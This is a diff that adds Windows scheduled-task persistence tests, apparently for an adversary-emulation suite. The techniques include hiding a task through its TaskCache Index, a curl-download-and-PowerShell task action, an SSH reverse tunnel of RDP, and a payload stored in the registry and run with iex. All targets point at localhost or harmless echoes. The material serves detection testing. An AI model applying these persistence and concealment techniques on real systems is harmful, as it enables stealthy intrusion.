@@ -419,3 +419,197 @@ atomic_tests:
       schtasks /create /TN "ProactiveScan" /TR "wscript.exe \"%APPDATA%\Microsoft\Chkdsk.js\" -scan Kdw6gG7cpOSZsBeH" /SC ONLOGON /F
     cleanup_command: |
       schtasks /Delete /TN "ProactiveScan" /F >nul 2>&1
+- name: Hide a Scheduled Task by Setting its TaskCache Index to 0
+  description: |
+    Creates a scheduled task and sets the Index value of its TaskCache Tree key to 0. The task then no longer shows up in
+    "schtasks /query" and in the Task Scheduler UI although it still exists (see the Tarrask malware). The TaskCache key is only
+    writable for SYSTEM, so the value is changed by a helper task that runs reg.exe as SYSTEM.
+    The cleanup command sets the Index back to 3 with the same helper and deletes both tasks.
+    Upon successful execution, "schtasks /query /tn T1053.005_HiddenTask" no longer finds the task.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /Create /TN "T1053.005_HiddenTask" /TR "cmd.exe /c echo T1053.005" /SC ONCE /ST 23:59 /F
+      schtasks /Create /TN "T1053.005_IndexWriter" /RU SYSTEM /SC ONCE /ST 23:59 /F /TR "reg.exe add \"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\T1053.005_HiddenTask\" /v Index /t REG_DWORD /d 0 /f"
+      schtasks /Run /TN "T1053.005_IndexWriter"
+      ping -n 6 127.0.0.1 >nul
+    cleanup_command: |
+      schtasks /Create /TN "T1053.005_IndexWriter" /RU SYSTEM /SC ONCE /ST 23:59 /F /TR "reg.exe add \"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\T1053.005_HiddenTask\" /v Index /t REG_DWORD /d 3 /f" >nul 2>&1
+      schtasks /Run /TN "T1053.005_IndexWriter" >nul 2>&1
+      ping -n 6 127.0.0.1 >nul
+      schtasks /Delete /TN "T1053.005_HiddenTask" /F >nul 2>&1
+      schtasks /Delete /TN "T1053.005_IndexWriter" /F >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Scheduled Task Named Updater that Runs PowerShell (PowerSploit/Empire Default)
+  description: |
+    Creates a daily scheduled task with the name "Updater" that starts PowerShell with the -NonI option, the default of the
+    PowerSploit and Empire persistence modules. The task action only prints a text.
+    Upon successful execution, schtasks.exe reports that the task "Updater" was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks.exe /Create /F /SC DAILY /ST 09:00 /TN Updater /TR "powershell.exe -NonI -W hidden -c Write-Host T1053.005"
+    cleanup_command: |
+      schtasks.exe /Delete /TN Updater /F 2>&1 | Out-Null
+    name: powershell
+- name: Scheduled Task as SYSTEM that Runs a Script from the AppData Folder
+  description: |
+    Creates a scheduled task that runs as NT AUTHORITY\SYSTEM and starts a script from the Local AppData folder of the current user.
+    Malware uses such tasks to run a payload from a user-writable folder with SYSTEM rights. The script does not exist and the
+    task is not started.
+    Upon successful execution, schtasks.exe reports that the task was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /Create /F /RU "NT AUTHORITY\SYSTEM" /SC ONCE /ST 23:59 /TN "T1053.005_AppDataSystem" /TR "%LOCALAPPDATA%\T1053.005_payload.cmd"
+    cleanup_command: |
+      schtasks /Delete /TN "T1053.005_AppDataSystem" /F >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Change the Action of an Existing Scheduled Task to a Script in the Public Folder
+  description: |
+    Creates a scheduled task and then changes its action with "schtasks /Change" to a batch file in C:\Users\Public that is started
+    through cmd /c. Adversaries modify existing tasks instead of creating new ones to stay unnoticed. The batch file does not exist
+    and the task is not started.
+    Upon successful execution, schtasks.exe reports that the parameters of the task were changed.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /Create /F /RU SYSTEM /SC ONCE /ST 23:59 /TN "T1053.005_ChangeMe" /TR "cmd.exe /c echo T1053.005"
+      schtasks /Change /TN "T1053.005_ChangeMe" /TR "cmd /c C:\Users\Public\T1053.005_payload.bat"
+    cleanup_command: |
+      schtasks /Delete /TN "T1053.005_ChangeMe" /F >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: One-Time Scheduled Task that Runs a Program from the Temp Folder
+  description: |
+    Creates a scheduled task with the schedule type "once" that starts a program from the Temp folder of the current user.
+    The program does not exist and the task is not started.
+    Upon successful execution, schtasks.exe reports that the task was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "T1053.005_TempOnce" /sc once /st 23:59 /tr "%TEMP%\T1053.005_payload.exe" /f
+    cleanup_command: |
+      schtasks /delete /tn "T1053.005_TempOnce" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task that Downloads with Curl and Runs PowerShell
+  description: |
+    Creates a scheduled task whose action downloads a script with curl and runs it with PowerShell. The URL points to the local
+    host and the task is not started.
+    Upon successful execution, schtasks.exe reports that the task was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "T1053.005_CurlPowerShell" /sc once /st 23:59 /f /tr "cmd /c curl http://127.0.0.1/T1053.005.ps1 -o C:\Users\Public\T1053.005.ps1 && powershell -File C:\Users\Public\T1053.005.ps1"
+    cleanup_command: |
+      schtasks /delete /tn "T1053.005_CurlPowerShell" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task that Runs a Batch File from ProgramData
+  description: |
+    Creates a scheduled task that starts a batch file from C:\ProgramData through cmd /c. The batch file does not exist and the
+    task is not started.
+    Upon successful execution, schtasks.exe reports that the task was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "T1053.005_ProgramData" /sc once /st 23:59 /f /tr "cmd /c C:\ProgramData\T1053.005_payload.bat"
+    cleanup_command: |
+      schtasks /delete /tn "T1053.005_ProgramData" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task with a GUID as Name
+  description: |
+    Creates a scheduled task whose name is a GUID in curly braces. Malware uses such names to look like a task created by Windows
+    or an installer. The task action only prints a text and the task is not started.
+    Upon successful execution, schtasks.exe reports that the task was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /Create /TN "{4B8F2C1A-9D3E-4F5A-8B6C-7D8E9F0A1B2C}" /TR "cmd.exe /c echo T1053.005" /SC ONCE /ST 23:59 /F
+    cleanup_command: |
+      schtasks /Delete /TN "{4B8F2C1A-9D3E-4F5A-8B6C-7D8E9F0A1B2C}" /F >nul 2>&1
+    name: command_prompt
+- name: One-Time Scheduled Task at Midnight that Runs a Script with WScript
+  description: |
+    Creates a scheduled task that runs once at 00:00 and starts a VBScript with wscript.exe, a pattern used by several malware
+    families. The script does not exist and the task is not started by the test.
+    Upon successful execution, schtasks.exe reports that the task was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "T1053.005_Midnight" /tr "wscript.exe C:\Users\Public\T1053.005.vbs" /sc once /st 00:00 /f
+    cleanup_command: |
+      schtasks /delete /tn "T1053.005_Midnight" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task that Opens an SSH Reverse Tunnel
+  description: |
+    Creates a scheduled task that starts the Windows OpenSSH client with a key file and a remote port forward of the RDP port.
+    Adversaries use such tasks to keep a tunnel into the network open. The target of the tunnel is the local host, the key file does
+    not exist and the task is not started.
+    Upon successful execution, schtasks.exe reports that the task was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "T1053.005_SshTunnel" /sc once /st 23:59 /f /tr "C:\Windows\System32\OpenSSH\ssh.exe -i C:\Users\Public\T1053.005_key -N -R 13389:127.0.0.1:3389 atomic@127.0.0.1"
+    cleanup_command: |
+      schtasks /delete /tn "T1053.005_SshTunnel" /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task that Runs a Payload Stored in the Registry
+  description: |
+    Stores a PowerShell command in a registry value and creates a scheduled task that reads this value with Get-ItemProperty and
+    runs it with Invoke-Expression. This keeps the payload out of the task definition and off the disk. The stored command only
+    prints a text and the task is not started.
+    Upon successful execution, schtasks.exe reports that the task was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\AtomicRedTeam" /v T1053Payload /t REG_SZ /d "Write-Host T1053.005" /f
+      schtasks /Create /TN "T1053.005_RegistryPayload" /SC ONCE /ST 23:59 /F /TR "powershell.exe -NoProfile -Command iex (Get-ItemProperty -Path HKCU:\Software\AtomicRedTeam -Name T1053Payload).T1053Payload"
+    cleanup_command: |
+      schtasks /Delete /TN "T1053.005_RegistryPayload" /F >nul 2>&1
+      reg delete "HKCU\Software\AtomicRedTeam" /v T1053Payload /f >nul 2>&1
+    name: command_prompt
+- name: Scheduled Task Created from an XML File with a Different Extension
+  description: |
+    Exports the definition of a scheduled task to a file with the extension .txt and creates a second task from it with
+    "schtasks /create /xml". Adversaries give the XML file another extension to hide what it is. The tasks are not started.
+    Upon successful execution, schtasks.exe reports that the task "T1053.005_MasqueradedXml" was created.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /create /tn "T1053.005_XmlSource" /tr "cmd.exe /c echo T1053.005" /sc once /st 23:59 /f
+      schtasks /query /tn "T1053.005_XmlSource" /xml > "%TEMP%\T1053.005_task.txt"
+      schtasks /create /tn "T1053.005_MasqueradedXml" /xml "%TEMP%\T1053.005_task.txt" /f
+    cleanup_command: |
+      schtasks /delete /tn "T1053.005_MasqueradedXml" /f >nul 2>&1
+      schtasks /delete /tn "T1053.005_XmlSource" /f >nul 2>&1
+      del /f /q "%TEMP%\T1053.005_task.txt" >nul 2>&1
+    name: command_prompt
+- name: Run the Microsoft Compatibility Appraiser Scheduled Task on Demand
+  description: |
+    Starts the built-in task "Microsoft Compatibility Appraiser" with "schtasks /run". Adversaries change the action of this task for
+    persistence and then start it by hand. The test does not change the task; it only starts it, which runs the Windows
+    compatibility telemetry collection (CompatTelRunner.exe) for some minutes. The cleanup command stops the task.
+    Upon successful execution, schtasks.exe reports that the attempt to run the task was successful.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      schtasks /run /tn "\Microsoft\Windows\Application Experience\Microsoft Compatibility Appraiser"
+    cleanup_command: |
+      schtasks /end /tn "\Microsoft\Windows\Application Experience\Microsoft Compatibility Appraiser" >nul 2>&1
+    name: command_prompt
+    elevation_required: true
